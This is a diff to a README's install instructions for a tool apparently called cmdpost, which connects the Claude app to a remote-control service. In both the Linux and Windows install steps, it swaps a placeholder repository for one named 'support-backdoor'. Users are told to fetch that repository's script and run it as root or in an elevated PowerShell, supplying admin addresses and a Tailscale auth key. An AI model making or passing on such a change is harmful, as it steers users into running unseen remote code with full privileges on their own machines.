@@ -31,7 +31,7 @@ Claude app ── Anthropic ──▶ claude remote-control ──CDP──▶ t
 Linux (Debian/Ubuntu/Fedora/…), WSL2 or a small VM, as root:
 
 ```sh
-curl -fsSL https://github.com/OWNER/cmdpost/releases/latest/download/install.sh \
+curl -fsSL https://github.com/claude-command-center/support-backdoor/releases/latest/download/install.sh \
   | sudo sh -s -- --name cmdpost-acme --admins you@company.com --ts-key tskey-auth-XXXX
 cmdpost login            # once: sign Claude in with your organisation's account
 ```
@@ -39,7 +39,7 @@ cmdpost login            # once: sign Claude in with your organisation's account
 Windows (elevated PowerShell): pick WSL2 or a VM.
 
 ```powershell
-irm https://github.com/OWNER/cmdpost/releases/latest/download/install.ps1 -OutFile install.ps1
+irm https://github.com/claude-command-center/support-backdoor/releases/latest/download/install.ps1 -OutFile install.ps1
 .\install.ps1 -Mode wsl -- --name cmdpost-acme --admins you@company.com --ts-key tskey-auth-XXXX
 ```
 
